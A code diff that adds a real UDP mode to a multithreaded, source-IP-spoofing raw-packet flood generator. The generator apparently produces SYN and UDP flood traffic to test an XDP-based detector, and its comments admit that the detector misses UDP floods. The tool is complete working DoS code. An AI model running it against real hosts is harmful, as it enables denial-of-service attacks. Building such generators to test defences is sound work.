@@ -12,6 +12,7 @@
 #include <net/ethernet.h>
 #include <netinet/ip.h>
 #include <netinet/tcp.h>
+#include <netinet/udp.h>
 #include <sys/socket.h>
 #include <net/if.h>
 #include <linux/if_packet.h>
@@ -35,6 +36,7 @@ struct thread_args {
     uint16_t dst_port;
     int ifindex;
     uint64_t sent;
+    int use_udp;   // 0 = TCP SYN (original behavior), 1 = real UDP datagrams
 };
 
 static uint16_t checksum(const void *data, size_t len) {
@@ -84,7 +86,17 @@ static void *worker_loop(void *arg) {
     struct iovec iov[BATCH_SIZE];
     struct mmsghdr msgs[BATCH_SIZE];
 
-    const uint16_t ip_tot_len = sizeof(struct iphdr) + sizeof(struct tcphdr);
+    // Real UDP datagrams, not TCP SYN packets relabeled - udp_flood used to
+    // call this same TCP-only path at a UDP-conventional port, which meant
+    // "udp_flood" in the dataset was never actually UDP traffic at all, and
+    // happened to be caught by the exact same kernel SYN-rate-limiter as
+    // volumetric_syn_flood. There's no UDP-specific rate limiter anywhere
+    // in xdp_prog.bpf.c (checked directly - it only bumps a UDP protocol
+    // counter, never inspects UDP headers), so genuine UDP flood traffic is
+    // expected to go undetected - another honest, documented gap, not a bug.
+    const uint16_t ip_tot_len = t->use_udp
+        ? sizeof(struct iphdr) + sizeof(struct udphdr)
+        : sizeof(struct iphdr) + sizeof(struct tcphdr);
 
     for (int i = 0; i < BATCH_SIZE; ++i) {
         memset(packet_buf[i], 0, FRAME_SIZE);
@@ -109,21 +121,34 @@ static void *worker_loop(void *arg) {
         iph->id = htons(1000 + i);
         iph->frag_off = 0;
         iph->ttl = 64;
-        iph->protocol = IPPROTO_TCP;
+        iph->protocol = t->use_udp ? IPPROTO_UDP : IPPROTO_TCP;
         iph->saddr = t->src_ip;
         iph->daddr = t->dst_ip;
         iph->check = checksum(iph, sizeof(struct iphdr));
 
-        // Layer 4: TCP SYN Header (20 bytes)
-        struct tcphdr *tcph = (struct tcphdr *)((char *)iph + sizeof(struct iphdr));
-        tcph->source = htons(1024 + (i % 60000));
-        tcph->dest = htons(t->dst_port);
-        tcph->seq = htonl(100000 + i);
-        tcph->ack_seq = 0;
-        tcph->doff = 5;
-        tcph->syn = 1;
-        tcph->window = htons(65535);
-        tcph->check = 0;
+        if (t->use_udp) {
+            // Layer 4: real UDP header (8 bytes), no payload beyond it.
+            // check = 0 is a valid "no checksum computed" value for IPv4
+            // UDP (RFC 768) - real-world flood tools routinely skip it
+            // for the same reason this one does: it costs a pseudo-header
+            // computation per packet for no detection-relevant benefit.
+            struct udphdr *udph = (struct udphdr *)((char *)iph + sizeof(struct iphdr));
+            udph->source = htons(1024 + (i % 60000));
+            udph->dest = htons(t->dst_port);
+            udph->len = htons(sizeof(struct udphdr));
+            udph->check = 0;
+        } else {
+            // Layer 4: TCP SYN Header (20 bytes)
+            struct tcphdr *tcph = (struct tcphdr *)((char *)iph + sizeof(struct iphdr));
+            tcph->source = htons(1024 + (i % 60000));
+            tcph->dest = htons(t->dst_port);
+            tcph->seq = htonl(100000 + i);
+            tcph->ack_seq = 0;
+            tcph->doff = 5;
+            tcph->syn = 1;
+            tcph->window = htons(65535);
+            tcph->check = 0;
+        }
 
         iov[i].iov_base = packet_buf[i];
         iov[i].iov_len = FRAME_SIZE;
@@ -150,8 +175,9 @@ static void *worker_loop(void *arg) {
 
 int main(int argc, char **argv) {
     if (argc < 3) {
-        fprintf(stderr, "Usage: %s <target_ip> <src_ip_to_spoof> [threads] [interface] [port]\n", argv[0]);
-        fprintf(stderr, "Example: sudo %s 198.51.100.1 198.51.100.2 4 veth-gen 80\n", argv[0]);
+        fprintf(stderr, "Usage: %s <target_ip> <src_ip_to_spoof> [threads] [interface] [port] [proto]\n", argv[0]);
+        fprintf(stderr, "Example: sudo %s 198.51.100.1 198.51.100.2 4 veth-gen 80 tcp\n", argv[0]);
+        fprintf(stderr, "[proto] is 'tcp' (default, SYN flood) or 'udp' (real UDP datagrams).\n");
         return 1;
     }
 
@@ -163,6 +189,7 @@ int main(int argc, char **argv) {
     int num_threads = (argc >= 4) ? atoi(argv[3]) : 4;
     const char *iface = (argc >= 5) ? argv[4] : "veth-gen";
     uint16_t port = (argc >= 6) ? atoi(argv[5]) : 80;
+    int use_udp = (argc >= 7) ? (strcmp(argv[6], "udp") == 0) : 0;
 
     if (num_threads < 1) num_threads = 1;
     if (num_threads > 32) num_threads = 32;
@@ -189,6 +216,7 @@ int main(int argc, char **argv) {
     printf(" 🚀 L2 Raw Frame Batch Generator (AF_PACKET)\n");
     printf(" Interface   : %s (ifindex %u)\n", iface, ifindex);
     printf(" Target IP   : %s:%d\n", dst_ip_str, port);
+    printf(" Protocol    : %s\n", use_udp ? "UDP (real datagrams)" : "TCP (SYN flood)");
     printf(" Source IP   : %s (Simulated Attacker)\n", src_ip_str);
     printf(" Threads     : %d (Batch size: %d frames/syscall)\n", num_threads, BATCH_SIZE);
     printf(" Press Ctrl+C to stop.\n");
@@ -203,6 +231,7 @@ int main(int argc, char **argv) {
         args[i].dst_port = port;
         args[i].ifindex = ifindex;
         args[i].sent = 0;
+        args[i].use_udp = use_udp;
         if (pthread_create(&threads[i], NULL, worker_loop, &args[i]) != 0) {
             perror("pthread_create");
             return 1;
